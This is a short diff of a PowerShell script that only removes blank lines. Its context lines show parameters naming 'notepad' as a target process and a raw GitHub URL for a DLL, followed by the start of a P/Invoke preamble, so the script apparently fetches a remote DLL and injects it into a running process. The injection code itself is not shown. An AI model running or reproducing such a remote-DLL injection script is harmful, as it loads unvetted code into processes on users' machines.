@@ -1,4 +1,3 @@
-
 param(
     [string]$TargetName = "notepad",
     [string]$DllUrl = "https://raw.githubusercontent.com/EIEI12344/Flex/refs/heads/main/asd.dll",
@@ -10,7 +9,6 @@ param(
 
 Set-StrictMode -Version Latest
 $ErrorActionPreference = "Stop"
-
 Add-Type @"
 using System;
 using System.Runtime.InteropServices;
